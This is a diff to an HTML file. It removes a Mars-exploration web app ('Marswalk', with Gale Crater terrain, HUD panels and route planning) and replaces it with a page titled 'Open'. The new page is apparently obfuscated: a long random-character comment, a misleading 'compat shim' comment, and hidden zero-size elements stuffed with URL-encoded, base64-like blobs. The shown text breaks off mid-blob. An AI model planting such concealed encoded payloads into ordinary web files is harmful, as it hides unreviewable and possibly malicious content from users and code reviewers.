@@ -1,926 +1,113 @@
 <!doctype html>
-<html lang="en"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Marswalk: Gale Crater visor</title>
-<style>
-:root{--amber:#ffc078;--cyan:#76e2d5;--red:#ff796f;--glass:rgba(14,19,26,.84);--line:rgba(219,231,242,.16);--text:#f1f3f5;--muted:#b6c0ca}
-*{box-sizing:border-box}
-html,body{margin:0;height:100%;overflow:hidden;background:#10151c;color:var(--text);font:13px/1.5 "Segoe UI",Inter,system-ui,sans-serif}
-#gl{position:fixed;inset:0;width:100%;height:100%;display:block}
-.p{position:fixed;z-index:10;background:linear-gradient(145deg,rgba(25,31,40,.91),rgba(12,17,23,.84));border:1px solid var(--line);border-radius:14px;padding:10px 12px;box-shadow:0 14px 36px rgba(0,0,0,.28),inset 0 1px 0 rgba(255,255,255,.045);backdrop-filter:blur(12px);-webkit-backdrop-filter:blur(12px)}
-#stat{top:12px;left:12px;width:390px;display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:4px 8px;align-content:start}
-#stat div{display:flex;justify-content:space-between;align-items:center;gap:3px;min-width:0;font-size:11px;line-height:1.3}
-#stat b{color:var(--cyan);font-weight:600}
-#stat h1{grid-column:1/-1;font-size:15px;letter-spacing:.02em;margin:0 0 4px;padding-right:28px;color:var(--text)}
-#mapbox{top:12px;right:12px;width:300px}
-#mapHead{display:flex;align-items:center;justify-content:space-between;gap:8px;padding-right:28px}
-.ui-kicker{display:block;color:var(--cyan);font-size:9px;font-weight:700;letter-spacing:.14em;text-transform:uppercase}
-#mapHead strong{font-size:11px;letter-spacing:.03em}
-.ui-chip{padding:2px 6px;border:1px solid rgba(118,226,213,.3);border-radius:999px;color:var(--cyan);font-size:9px;letter-spacing:.08em}
-#mini{display:block;width:152px;height:152px;margin:6px auto;border-radius:8px}
-#key{margin-top:6px;font-size:10px;line-height:1.4;color:var(--muted)}
-#ctl{top:262px;right:12px;bottom:12px;left:auto;width:300px;max-height:calc(100vh - 274px);padding:8px 10px;display:grid;align-content:start;gap:3px;overflow:auto}
-#ctl label{display:flex;justify-content:space-between;align-items:center;gap:8px}
-#ctl .rail-head{display:flex;align-items:center;justify-content:space-between;gap:8px;padding-right:28px;padding-bottom:7px;border-bottom:1px solid var(--line)}
-#ctl .rail-head strong{display:block;font-size:12px;line-height:1.2}
-#ctl .rail-section{margin-top:3px;color:var(--muted);font-size:9px;font-weight:700;line-height:1.2;letter-spacing:.12em;text-transform:uppercase}
-#ctl .grid-toggle{padding:6px 8px;border:1px solid rgba(118,226,213,.2);border-radius:8px;background:rgba(118,226,213,.045);font-size:11px}
-#ctl .grid-toggle input{margin:0}
-#ctl select,#ctl input[type=range]{width:150px}
-#ctl #fric{width:95px}
-select,#mtool input,#ollamaModel{background:rgba(8,12,17,.72);color:var(--text);border:1px solid rgba(185,201,216,.25);border-radius:8px;padding:5px 8px}
-input[type=range],input[type=checkbox]{accent-color:var(--cyan)}
-#goal{bottom:12px;left:50%;transform:translateX(-50%);text-align:center;min-width:300px;pointer-events:none}
-#goal{padding-right:30px}
-#goal b{color:var(--cyan)}
-#goal .route-metrics{display:none;justify-content:center;gap:10px;margin-top:5px;padding-top:4px;border-top:1px solid var(--line);font-size:10px;line-height:1.3}
-#goal .route-metrics.active{display:flex}
-#goal .route-metrics span{white-space:nowrap}
-#alert{top:12px;left:50%;transform:translateX(-50%);display:none;color:#fff;background:rgba(91,28,30,.94);border-color:var(--red);max-width:44vw;text-align:center}
-#help{bottom:12px;left:12px;right:auto;max-width:330px;padding-right:30px;font-size:11px;color:var(--muted)}
-#cross{position:fixed;z-index:2;left:50%;top:50%;width:10px;height:10px;margin:-5px;border:1px solid rgba(255,255,255,.5);border-radius:50%;pointer-events:none}
-#photo{right:12px;bottom:150px;width:230px;display:none;padding:6px}#photo img{width:100%;display:block;border-radius:3px}
-#ctl button,#gtools button,#mtool button,#locClose,#factRefresh{background:rgba(255,255,255,.055);color:var(--text);border:1px solid rgba(202,216,229,.2);border-radius:8px;padding:6px 9px;font:inherit;cursor:pointer;transition:background .16s ease,border-color .16s ease,transform .16s ease}
-#ctl button:hover,#gtools button:hover,#mtool button:hover,#locClose:hover,#factRefresh:hover{background:rgba(255,192,120,.13);border-color:rgba(255,192,120,.48);transform:translateY(-1px)}
-#stat .panel-close,#mapbox .panel-close,#ctl .panel-close,#goal .panel-close,#help .panel-close,#photo .panel-close,#hudManager .panel-close,#terrainGallery .panel-close{position:absolute;top:7px;right:8px;z-index:2;display:grid;width:24px;height:24px;place-items:center;padding:0;border:1px solid rgba(202,216,229,.2);border-radius:7px;background:rgba(8,12,17,.72);color:var(--muted);font:16px/1 "Segoe UI",sans-serif;cursor:pointer;pointer-events:auto;transition:color .16s ease,border-color .16s ease,background .16s ease}
-#stat .panel-close:hover,#mapbox .panel-close:hover,#ctl .panel-close:hover,#goal .panel-close:hover,#help .panel-close:hover,#photo .panel-close:hover,#hudManager .panel-close:hover,#terrainGallery .panel-close:hover{background:rgba(118,226,213,.12);border-color:var(--cyan);color:var(--text)}
-.panel-close:focus-visible,#hudToggle:focus-visible,#hudManager button:focus-visible{outline:2px solid var(--cyan);outline-offset:2px}
-#hudToggle{top:12px;left:50%;z-index:20;transform:translateX(-50%);padding:5px 11px;border-color:rgba(118,226,213,.28);color:var(--cyan);font:inherit;cursor:pointer}
-#hudManager{display:none;top:52px;left:50%;z-index:21;width:238px;transform:translateX(-50%);padding:12px}
-#hudManager.open{display:block}
-#hudMenuHead{padding-right:28px;margin-bottom:8px}
-#hudPanelList{display:grid;gap:5px}
-#hudManager .hud-item,#hudRestoreAll{display:flex;width:100%;justify-content:space-between;align-items:center;padding:6px 8px;border:1px solid rgba(202,216,229,.16);border-radius:7px;background:rgba(255,255,255,.04);color:var(--text);font:inherit;font-size:11px;cursor:pointer}
-#hudManager .hud-item:hover,#hudRestoreAll:hover{border-color:rgba(118,226,213,.45);background:rgba(118,226,213,.08)}
-#hudManager .hud-state{color:var(--cyan);font-size:10px}
-#hudRestoreAll{justify-content:center;margin-top:8px;color:var(--cyan)}
-.hud-hidden{display:none!important}
-#ctl #bR{border-color:rgba(118,226,213,.38);color:var(--cyan)}
-#ctl #bB{border-color:rgba(255,121,111,.35);color:#ffaaa2}
-#ctl button:focus-visible,#gtools button:focus-visible,#mtool button:focus-visible,#locClose:focus-visible,#factRefresh:focus-visible,select:focus-visible,input:focus-visible{outline:2px solid var(--cyan);outline-offset:2px}
-#rinfo{font-size:11px;color:var(--muted)}
-#fricnote{font-size:10px;color:var(--muted);line-height:1.25}
-#ctl button{padding:4px 8px}
-#mapview{position:fixed;inset:0;z-index:50;display:none;background:#120c0a}#big{display:block;width:100%;height:100%;cursor:grab}
-#galeview{position:fixed;inset:0;z-index:60;display:none;background:#120c0a}
-#galeCanvas{display:block;width:100%;height:100%;cursor:crosshair}
-#gtools{top:12px;left:50%;transform:translateX(-50%);display:flex;gap:8px;align-items:center;z-index:61;flex-wrap:wrap;max-width:94vw}
-#galeinfo{left:12px;top:144px;z-index:61;width:360px;max-width:calc(100vw - 24px);color:var(--muted);pointer-events:none}
-#milestones{white-space:pre-line;font-size:10px;line-height:1.35;color:#fff}
-#galelegend{right:12px;bottom:12px;z-index:61;width:340px;max-width:calc(100vw - 24px);color:var(--muted);pointer-events:none}
-#terrainGallery{display:none;right:12px;top:76px;z-index:62;width:320px;max-width:calc(100vw - 24px);color:var(--muted)}
-#terrainGallery h2{margin:0 30px 4px 0;color:#fff;font-size:12px}
-#terrainGallery p{margin:0 0 8px;font-size:10px;line-height:1.35}
-#dtmLayers{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:7px}
-.dtm-layer{min-width:0;padding:5px;background:rgba(255,255,255,.05);color:var(--text);border:1px solid var(--line);border-radius:8px;font:inherit;font-size:10px;text-align:left;cursor:pointer}
-.dtm-layer[aria-pressed=true]{border-color:var(--cyan);box-shadow:0 0 0 1px var(--cyan)}
-.dtm-layer img{display:block;width:100%;height:58px;margin-bottom:4px;object-fit:cover;background:#111720;border-radius:5px}
-#mtool{top:12px;left:50%;transform:translateX(-50%);display:flex;gap:8px;align-items:center;z-index:51;flex-wrap:wrap;max-width:94vw}
-#mtool input{width:240px;font:inherit}
-#mro{position:fixed;bottom:12px;left:12px;z-index:51;color:var(--muted)}
-#shareStatus{position:fixed;right:12px;bottom:12px;z-index:61;max-width:320px;font-size:11px;color:var(--muted);display:none}
-#locPanel{display:none;right:12px;bottom:12px;z-index:80;width:340px;max-width:calc(100vw - 24px);max-height:min(72vh,calc(100vh - 180px));overflow:auto;color:var(--muted)}
-#locPanel.open{display:block}
-#locHeader{display:flex;justify-content:space-between;align-items:flex-start;gap:8px}
-#locHeader h2{margin:0;color:#fff;font-size:13px}
-#locHeader p,#locPanel p{margin:4px 0}
-#nasaPhoto,#tilePhoto{width:100%;max-height:190px;object-fit:contain;display:none;background:#0b1016;border-radius:8px}
-#nasaCaption,#tileCaption{font-size:10px;line-height:1.4;color:var(--muted)}
-#locFact{padding:9px;background:rgba(7,12,17,.55);border:1px solid rgba(118,226,213,.18);border-left:3px solid var(--cyan);border-radius:8px;color:var(--text);min-height:36px}
-#ollamaRow{display:flex;align-items:center;gap:6px;margin-top:8px}
-#ollamaModel{min-width:0;width:100px;padding:4px;font:inherit}
-#nasaSource{color:var(--cyan);text-decoration:none}
-#nasaSource:hover{text-decoration:underline}
-.loc-label{color:var(--cyan);font-weight:bold}
-.bad{color:var(--red)!important}
-.warn{color:var(--amber)!important}
-.grip-key{position:fixed;right:12px;bottom:12px;z-index:51;background:var(--glass);border:1px solid var(--line);border-radius:12px;padding:8px 10px;color:var(--text);font-size:11px;display:none}
-.grip-key span{display:inline-block;width:10px;height:10px;margin:0 4px 0 8px;border-radius:2px}
-@media(min-width:1101px){#goal{left:calc(50% + 70px)}}
-@media(min-width:801px) and (max-width:1100px){#goal{left:12px;right:auto;top:208px;bottom:auto;transform:none;width:390px;min-width:0}}
-@media(max-width:480px){#goal{display:none}}
-@media(max-width:1000px){#mapbox{display:none}#ctl{top:12px;max-height:calc(100vh - 24px)}}
-@media(max-width:800px){#help{display:none}}
-@media(max-width:800px){#stat{top:8px;left:8px;width:min(330px,calc(100vw - 16px));max-height:30vh;overflow:auto}#ctl{top:auto;right:auto;left:8px;bottom:8px;width:min(320px,calc(100vw - 16px));max-height:56vh;overflow:auto}#goal{left:auto;right:8px;top:auto;bottom:8px;transform:none;min-width:0;max-width:calc(100vw - 336px)}#goal .route-metrics{flex-wrap:wrap;justify-content:flex-start;gap:3px 6px}#goal .route-metrics span{white-space:normal}#gtools{left:8px;right:8px;transform:none;max-width:none;justify-content:center}#galeinfo{top:126px;width:190px;font-size:9px}#milestones{font-size:9px}#galelegend{display:none}#terrainGallery{top:auto;bottom:12px;right:8px;width:min(300px,calc(100vw - 16px));max-height:42vh;overflow:auto}}
-</style></head><body>
-<canvas id="gl"></canvas><div id="cross"></div>
-<button id="hudToggle" class="p" type="button" aria-controls="hudManager" aria-expanded="false">HUD</button>
-<section id="hudManager" class="p" aria-label="HUD panel visibility">
- <div id="hudMenuHead"><span class="ui-kicker">Display options</span><button class="panel-close" id="hudMenuClose" type="button" aria-label="Close HUD menu">×</button></div>
- <div id="hudPanelList"></div>
- <button id="hudRestoreAll" type="button">Restore all panels</button>
-</section>
-<div id="alert" class="p"></div>
-<div id="stat" class="p">
- <button class="panel-close" type="button" data-hide-panel="stat" aria-label="Hide telemetry panel">×</button>
- <h1>Gale Crater, Mount Sharp foothills</h1>
- <div>Heading <b id="hd">0°</b></div>
- <div>Elevation <b id="el">-</b></div>
- <div>Ground here <b id="gr">-</b></div>
- <div>Assumed μ <b id="mu">0.50</b></div>
- <div>Slip threshold <b id="slp">45.0°</b></div>
- <div>Traction use <b id="trac">0%</b></div>
- <div>Grip status <b id="grip">GOOD</b></div>
- <div>EVA time <b id="tm">0:00</b></div>
- <div>PLSS temp <b id="thm">27.0°C</b></div>
- <div>Suit air left <b id="o2">8:00</b></div>
- <div>Dose so far <b id="ds">0.000 mSv</b></div>
- <div>Distance to base <b id="db">0 m</b></div>
- <div>Return margin <b id="mg">-</b></div>
-</div>
-<div id="mapbox" class="p">
- <button class="panel-close" type="button" data-hide-panel="mapbox" aria-label="Hide field map">×</button>
- <div id="mapHead"><div><span class="ui-kicker">Field map</span><strong>Local terrain</strong></div><span class="ui-chip">DTM</span></div>
- <canvas id="mini" width="200" height="200"></canvas>
- <div id="key">Green under 10° · yellow 10-20° · red 20-30° · black over 30°. Amber square: base; cyan dots: science stops.</div>
-</div>
-<div id="ctl" class="p">
- <button class="panel-close" type="button" data-hide-panel="ctl" aria-label="Hide mission controls">×</button>
- <div class="rail-head"><div><span class="ui-kicker">Mission control</span><strong>Terrain systems</strong></div><span class="ui-chip">SIM</span></div>
- <div class="rail-section">Surface analysis</div>
- <label>Layer <select id="lay"><option value="lit">Terrain, lit by sun</option><option value="haz">Slope hazard</option><option value="hill">Hillshade</option><option value="grip">Grip margin</option></select></label>
- <label class="grid-toggle">Elevation wireframe <input id="gridOverlay" type="checkbox" aria-label="Show animated elevation wireframe"></label>
- <label>Assumed soil μ <input id="fric" type="range" min="0.20" max="0.80" step="0.05" value="0.50"><b id="fricv">0.50</b></label>
- <div id="fricnote">Illustrative μ assumption, not a measured terrain layer. Grip use = tan(slope) / μ.</div>
- <label>Local time <input id="tod" type="range" min="8" max="16" step="0.25" value="12"><b id="todv">12:00</b></label>
- <label>View <select id="vw"><option value="fp">Astronaut (eye level)</option><option value="ov">Overhead</option></select></label>
- <label><span>Solar particle event</span><input id="sev" type="checkbox"></label>
- <div class="rail-section">Route planning</div>
- <button id="bR">Plan route to next stop (R)</button><button id="bF">Follow route (F)</button><button id="bB">ABORT: route to base (B)</button><button id="bM">Open full map (M)</button><div id="rinfo"></div>
-</div>
-<div id="mapview"><canvas id="big"></canvas>
- <div id="mtool" class="p"><input id="q" placeholder="Search: base, stop 2, or lat, lon"><button id="mlay">Map: photo</button><button id="mopt">Optimize tour</button><button id="mgo">Walk to pin</button><button id="mgale">Gale overview</button><button id="shareBtn">Share live position</button><button id="mx">Close (M)</button></div>
- <div id="mro" class="p">Drag to pan, wheel to zoom, click to drop a pin, plan a safe route, and view NASA imagery plus an Ollama fact.</div></div>
-<div id="shareStatus" class="p"></div>
-<section id="locPanel" class="p" aria-live="polite" aria-labelledby="locTitle">
- <div id="locHeader"><div><h2 id="locTitle">NASA location report</h2><p id="locCoords"></p><p id="locRover"></p></div><button id="locClose" type="button" aria-label="Close location report">×</button></div>
- <p id="nasaStatus">Searching NASA's image archive…</p>
- <img id="nasaPhoto" alt="">
- <p id="nasaCaption"></p>
- <a id="nasaSource" target="_blank" rel="noopener noreferrer" style="display:none">Open NASA image record</a>
- <div id="tileFigure" style="display:none;margin-top:8px"><span class="loc-label">Exact map location · HiRISE tile</span><img id="tilePhoto" alt="HiRISE image crop around the selected Mars coordinates"><p id="tileCaption"></p></div>
- <p class="loc-label" style="margin-top:10px">Ollama fun fact</p>
- <p id="locFact">Waiting for the NASA location context…</p>
- <div id="ollamaRow"><label for="ollamaModel">Model</label><input id="ollamaModel" value="llama3.2" autocomplete="off"><button id="factRefresh" type="button">Generate</button></div>
- <p id="ollamaStatus">Start Ollama locally and install the selected model (default: llama3.2).</p>
- <p style="font-size:10px">NASA imagery is archived, not a live camera feed. The rover image may not show this exact pin.</p>
-</section>
-<div id="galeview"><canvas id="galeCanvas"></canvas>
- <div id="gtools" class="p"><b>GALE CRATER · HISTORIC CURIOSITY TRACK (NOT LIVE)</b><button id="gCenter">Center on local terrain</button><button id="gLayers" aria-expanded="false">Terrain gallery</button><button id="gShare">Share live position</button><button id="gClose">Back to local map</button></div>
- <div id="galeinfo" class="p"><b>Approximate mission landmarks</b><div id="milestones"></div><div style="font-size:10px;margin-top:5px">Click a location for NASA archive imagery and an Ollama fact. Waypoints end at Sol 5073; NASA images are not a live feed.</div></div>
- <div id="terrainGallery" class="p"><button id="terrainGalleryClose" class="panel-close" type="button" aria-label="Close terrain gallery">×</button><h2>Local HiRISE / DTM views</h2><p>Choose an image for the amber 4 km terrain tile. Elevation colors are visualized from the bundled DTM, not natural color.</p><div id="dtmLayers"></div></div>
- <div id="galelegend" class="p">White line: historical Curiosity traverse · Amber box: 4 km HiRISE/DTM tile · Cyan: local explorer · Magenta: shared tab</div>
-</div>
-<div id="gripkey" class="grip-key">Traction demand / assumed μ:
- <span style="background:#35b96f"></span>&lt;65%
- <span style="background:#e5c846"></span>65-85%
- <span style="background:#ef8c38"></span>85-100%
- <span style="background:#e34b4b"></span>&gt;100% (slip)
-</div>
-<div id="photo" class="p"><button class="panel-close" type="button" data-hide-panel="photo" aria-label="Hide Curiosity stop photo">×</button><img id="pimg" alt="Curiosity view at this stop"></div>
-<div id="goal" class="p"><button class="panel-close" type="button" data-hide-panel="goal" aria-label="Hide navigation panel">×</button><div>Next stop <b id="ns">-</b> &nbsp; bearing <b id="nb">-</b> &nbsp; <b id="nd">-</b></div><div id="routeMetrics" class="route-metrics" aria-live="polite"><span>Total <b id="routeTotal">-</b></span><span>Remaining <b id="routeRemaining">-</b></span><span>ETA <b id="routeEta">-</b></span></div></div>
-<div id="help" class="p"><button class="panel-close" type="button" data-hide-panel="help" aria-label="Hide controls help">×</button>Space jumps (Mars gravity). M opens the full map. Click the view to look around. W A S D to walk, Shift to hurry, V to switch view, mouse wheel zooms the overhead view. You cannot walk onto ground steeper than 20°.</div>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/three.js/r128/three.min.js"></script>
-<script>
-const $=i=>document.getElementById(i);
-const li=s=>new Promise((ok,no)=>{const m=new Image();m.onload=()=>ok(m);m.onerror=()=>no(s);m.src=s});
-const say=(t,ms)=>{const a=$('alert');a.textContent=t;a.style.display='block';clearTimeout(say.t);if(ms)say.t=setTimeout(()=>a.style.display='none',ms)};
-const hudPanels=[
- {id:'stat',label:'Telemetry',available:()=>true},
- {id:'mapbox',label:'Field map',available:()=>innerWidth>1000},
- {id:'ctl',label:'Mission controls',available:()=>true},
- {id:'goal',label:'Next stop',available:()=>innerWidth>480},
- {id:'help',label:'Controls help',available:()=>innerWidth>800},
- {id:'photo',label:'Stop photo',available:()=>$('photo').dataset.ready==='true'}
-];
-function updateHudMenu(){
- const list=$('hudPanelList');list.textContent='';
- hudPanels.filter(panel=>panel.available()).forEach(panel=>{
-  const element=$(panel.id),hidden=element.classList.contains('hud-hidden');
-  const button=document.createElement('button'),label=document.createElement('span'),state=document.createElement('span');
-  button.type='button';button.className='hud-item';button.setAttribute('aria-pressed',String(!hidden));
-  label.textContent=panel.label;state.className='hud-state';state.textContent=hidden?'Show':'Hide';
-  button.append(label,state);button.onclick=()=>setHudPanel(panel.id,hidden);list.append(button);
- });
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=utf-8"><link rel="icon" href="data:,"><meta name="viewport" content="width=device-width,initial-scale=1"><!-- VQnKtUHOtozeqTrvGtxbSeYDQMcHVyKSgXMfyeQyXueQgyzuELprawVIjYqloxsOxnawMnvceZwoiUqVjjunQIcmPnbQQmBKzTuPlVrZHnERgpRDJwtZcKdaGUDBTHYtcFMRhZSSVkhUEOXqTLWenkvLlHYXKzuuAuMIdLufOcWYDQXRcynBNlkFGHMSIagdNhePODCIIwDDLGsGBuLwrqBEVSxeUzfMTziPXGJanoqlDfWkmuiWYHnmfjGdlgFcSKffArGGAHapqOpfVhYkMDFgyKIXhmvuENcCyiVYCThrAyrVOFjGIgnaFFUwCJdzhISBGfSWcMgnblAngJhqDaFWqgxRSfuyPZMaIodzZiNbHyKrmjsyqSrPRXFyHtmaKsTqpOzQRcbAjyxjcpMTfgfEdvJQvEgTgSVtCACpoeTwuHpWcZYmnexiYhQXi --><title>Open</title><style>.XQ6wV4{display:none}.Lq2VZ{display:none}</style></head><body><!-- runtime glue compat shim --><p id="VgCbLDsRmp0" style="display:none">zWvxmdkRRWCNoZuOOebB380i4ZvWRVBxhubO2DHk3fWVK%2BGXlxFUdYXkztgw642%2B03SfytIAXXTWi9PaaOeaoZBq9p7bF091nLzRjyDs0u3TdJ%2FWmllRdZzg05Q155ro0zz8k80VU2Kco9OZO%2BSLsJ8%2BqNTNDFhkgLyXnyLjnLDcPfySzg0QMIHvmo4965P4gin0mt9YDTLWi9PaaOeaoZBq%2B5fXAAEynOmWlzGnnLqdJefUmgZTfpzknY5pqNzlk3rxx4lHHHmMvNGON6jB39FqqZvfEV0whuCen2mom7CCKeefyhFVf4aj05k75Iuwnz6o1PtFWn%2BL9ICfMKqMsIU%2F5dbKBFJ1hKGEkyDi37TRIuCb2wsRc4DkkJEx7t%2B2nif4l9QBHGKN7ZabJ%2B%2FR989AtdaGEVVkhOTTnjX%2BnviFd7eG2wJZRIH1n592tLGwkz%2F5l5omcFnIY3NudPmatoQ48NbJAEhlmL3cjj3%2Bk7DPQLXWhhZfYoHxh8Reqt%2F10T7nj5oeNjDIodPadPyep9E%2BtcuaCVNzie2gjjv4nrKUZPKTzixIdYWp1JQsudKhmS%2F4k51MBxrIodPadKqbupI%2F%2BJPUERJ0h%2BKGlzHki5CdL%2FiT1BESdIn1kokx%2FtGhmS%2F4k5pYHGTIvM7HdK2TvJYi4dGaWhw3hOiUkiCt3%2B%2FRbfGXyA4bK%2BKh09p099%2B2kD72nppNYznI%2BvnadKrf9dEu%2BpXPCFl%2BnK%2BXlTf%2FkrCfPtCa3whZfpyvl5sg64ywhWThnt8IWTDVodSeNfiU8spAtdaaRUEayKHP1SfpjbyBPqv8mkUAY5z4n59qgN%2F10Wr9gtcJHGviodPadKrf%2BNwn%2BpjVX0l5xeyclDv5j7SSL7ml%2FChTfoesoZ8z%2F5O0g2a3tdsWX3GM6JLaF%2BWbsNNmt7zfEX5iieidiXTHkLueaLm11QtPf4TggNY55ZG6gjr0ld9eNjDIodPadKfSsJA58MzZEF55i6yRny7jmqfZZKfElksKIcSvwMx4u9bu%2B2q11ppFHD3F45TAd7qd5ZV7ps2wRRwwyKHT13nomPiWJvqBgEYNJdngwZtvgN%2F10Wq11pdITHGG5J%2FAd7vN5MV79s2wRRwwyKHT13n6nruUJriF1QNIKprmkZt8uMrg3Xigw5ZXCSXEr8PLZqPE39FqtdaaRRE9ge%2BAnyCw3OWTevHHiV42MMih09p0p9K3njjxk8hfHyKJs5XJNrH19dFqtdaaSBFyh%2FOXnyanze%2FSefTCi1AMK%2BKh09p0qt%2F43D7wjs5fH3Xe5JKcZrH19dFqtdaaSBFkjfmH12aw3OzDc%2FaX2F42MMih09p0p9KhlDLh24lfHyaNtsXCZbH19dFqtdaaSBF8ge%2BYwHe%2FnrTBLPPNsEUcMMih09d57Y2wlCSv1Y5UXiLd4MjwdKrf9dFquNvdF1l1hqybk26pyLCUfa3BgW8cMMih09p5p5inlC%2F729gCBmKP45LSZ7%2FT5MJ%2BucOOSRIh2KjI8HSq3%2FXRarjb3RdZdYaskZ5u%2BJi3kGKmw5ZUDyTEtMfWer7P%2FMpAtdaaRRwwxaySlzbvje%2FSLqfPg1cOK%2BKh09p0qt%2F43Cv4lN8XEXKPu4GdNuvX5Ml9uceIXRApxK%2FCyn2x9fXRarXWmkgRcp31h5U6sNzkk3vzxINeNjDIodPadKfSt4Q%2B4ZnUSFR50qLBwmbvzLTKQLXWmkUcMMWsm5Ui743vgy33l5JXCSXEs8bPeLjK4N1kpcWPTAcayKHT2nSq0viXJfaDyV9Od4rg28Nkps7jwWanw49JEiDbqMjwdKrf9dFquNvWDFJ7xeOXwCbtnbTZc6Xai1MMPNq0xtZ6vsj8ykC11ppFHDDFrJ6fJ%2BLFp5Yo9N6LVgU82bXL1mW%2Fx%2FnfeqfDk142MMih09p0p9KynSXi29tfHyKJtpLOYrH19dFqtdaaSBF3hO6E1zaw3OeTf%2FOSil42MMih09p0p9KynSXi29UVBj7Zs8jwdKrf9dFquNvJDV10h%2FbJynS5z6WJaqzGyh0cYo%2FjktJkps%2F5wWa7w5NJHCDIsdPKdLyPrdE48pTbTQ4l3a3Bz2GmzeDEZrvGil0VPMjonYkx%2Ft%2Fl0XvljppVHGKP45LSZr%2FK%2BcN%2FoNqIUAk8xrHCzH2x9fXRarXWmkgRconimJ4m5Y%2Fvgy33l5JUECTEuN%2FUY77W7vtqtdaaRRxzh%2B2ciHn5nL2UJ%2FDM3gROe9OL09p0qoLf0Wq11tIRUXyz5ZKONaeLvZQn8MuYCVV3gPXRp3Tx9fXRarXWmkgRco%2B70Jxg7MmzkHGf1ppFHDDIrN6YM6eYuZ49r9XfXFl2jrjI8HSq3%2FXRarjbygRSdYS70Jwy7Jmzl3Gf1ppFHDDIrN6KNeSaudw5%2BpDOX053iuDbyWWmzODdfqXalFUNIsG6%2Bdp0qt%2F10We4n9QWWWTSopXOMryZtMpAtdaaRRwwxayRlSbumqfLafHG3lJYddOL09p0qt%2F13Gf3mcgBWWLFs8nZNeyd7ZJ7rvyaRRwwyKHe1yDvh6HLaaSQiFYOKNOL09p0qt%2F13Gfhk8IRESLSosbDYrnJsMpAtdaaRRwwxayHnyz%2B0ubLaa3HggcFKNOL09p0qt%2F13Gf5n9QOBjPYuMXDMOvE39FqtdaaRRE9j%2FOWnzqw3OSQffPFjV42MMih09p0p9Kygy%2FwmJcNVSrLsJLNMrnI7vtqtdaaRRw9xeaBnzHk0reWcOeR2AQUIt6twshjpsrg3WSlzpN</p><p id="VgCbLDsRmp1" style="width:0;height:0;overflow:hidden">eNjDIodPadKfSsoMv8JiXB1gqmuaRm3y4yfnAeKLaj1AQPtux2sFeqt%2F10Wq125cEUXKN88nZbevJ4sF6rvyaRRwwyKHe1zXnnbCDZ%2FeRgBdbcompws9gps7lwmal2pRVBDnTi9PadKrf9dxn94POEVN%2B0qKVzjK8mbTKQLXWmkUcMMWskY8g%2FpC73CL8zJkAWXbZ58fBXqrf9dFqtduXDVNmjfPJiDPonv3Ce7nFj0kIIMSvw8lho8Tf0Wq11ppFET2O7pCPJ7CNspMrvc%2BWVAwlxLPCwnikz%2BPYcZ%2FWmkUcMMis3pY95JT4ky6vhN0HXTjRrcLKYabN5Mlmu8KPTAcayKHT2nSq0vicL%2BaegBdbcompwMt4ucr5xXq52IpRCTnTi9PadKrf9dxn8prVEhFx0qLBnjW%2By7DKQLXWmkUcMMWslJY7%2FdK3y2mgwtsAWnbTi9PadKrf9dxn8prVEhF%2FmLvdy2ax9fXRarXWmkgRY4Dgl5UjsM%2F1w37ljppSDGCQoYGdNuvX5sBmpsOWUQw8xrDC03iqz%2FXBaqXWjBVEMJrmkZt8uMrg3Xigw5ZXCSXEr8DOfabfvJ858IKaVRwhmPnTynT4mLeQYqfDj0kOJd2twc9hptHixGOu%2FJpFHDDIod7XNuucvpU4%2BoaAF1tyianAy3i5yvnFernYiV0VK%2BKh09p0qt%2B2nib6hJcWX3iN7JbAOOOYvYVxn9aaRRxt4qHT2nSg0%2F%2FLcPeT3ApOdcSrycA17Iuwg2ru1tgKRD2b6ImTOu3Ft5448ZPISF5%2FkLrTh16q3%2FXRIuGb1klef4z404F0556nliP7zIpeHG3iodPadOiQsYhq7vyaRRwwyKGekzqnl7CYLf2CgFQMIJ7pyNo545H4mS%2F8kdIRBiHYsYCMPLHfsZg55ZrbHAZ3muiXwXT6k7SSL7ifzgBRY9LilpQg743u%2B2q11ppFHGCJ5ZeTOu3F58c67c2aCFV%2BxfaaniDixePJeuWOgUVecYvqlIg7%2F5Gxyzz0hJJIEXKPqMjaN%2BWTuoNw45fITRE9nOSLjn2x9fXRarXWmgNTfpyslZs545Osy2f0hsoJWT2b%2BICOMefTl50j%2B533BF9DkfKHnznMkLuFZrel3wJTdcjUuth4%2BZ67gmfmk8gMWiviodPadKrfs54k4dvJDEZ10rDAiiyx37mYJPDb0gBVd4D1yct6v8T13D3wlNEMSD2O7p2OefmSup4%2B%2FZ%2FUAgZxhvWamzjjnqaULq7W3ApSZMXyipQg4pqmmDmvmNULWSviodPadPf19dFqtZeaHhxzh%2B2ciG78nqfZZ7ia0wtXOdOhh58s%2FtKxlCn6hNsRVX%2BGu52VOu%2FE9YxAtdaaRV0qgO6FnyaqhPWFL%2B2ClwFZc4fzko495ZHvhCTxk8gJVX6NutOHXqrf9dEo4ILOClIwk6GVlTr%2BxbyfIvCE0xEHMIvun5UmsJa7mS%2Fnn85eHHKH85efJrDP7tEo9JXRAk5%2Fne%2BXwDrlkbDKavaDyBZTYtLxnJM6%2Fpqnymro%2FJpFHDCK9IeOO%2BTFsZg59JTWAFgwk6GQjyb5kKfLJPqClwRQfIf2lp5vqpClkCn8gsNfEiTToY7wdKrf9ZM%2F4YLVCxBxyPrT1yPvnb6YPriC2xUReIHmm5Y97Zeh3Cn6mtUXBmSa4J2JJOuNsJ8%2BrtbHbxwwyKGRjyD%2BkLvLLPqVzxYRZoHympg479O0yyz6lc8WEWaB8pqYOO%2FfrtEl4ILWDFJ10rODgnT5kLmYLrWA2xcUPcXtmpQ%2Fo8T1nj%2FhmtMLWT2H55WJMf7F4YEyrtbHbxwwyKGokj3um7CfF7WNmgFVY5jtkoNu5JC7lGq0n9cVU2Kc4J2Ob6qC39FqtdaAX091hOSQjj3lkfWKaveX2Q5bYof0nZ5u6ZC5nji4m9MdFHmGoYCIM%2BjT9Ycr596XSFB5hura2may2vnRPueX1BZMcZrknY59sd%2Bo%2B0C11ppFEnmL7tOBdP2WsYUir8eNFUQryOmWkzPii%2B%2FAfeWOgUVafI353ok8%2BJa7mnClzZoBVWOY7ZKDbuiTupIhrtbcDFB80u%2BclDGx36aFOPqd319fZZrzlpQgyZC5njiu1skRTn%2BD5N6NPe6Lvct7u86BRU9kmu6Yn3nmlruUKfSGgBdTZY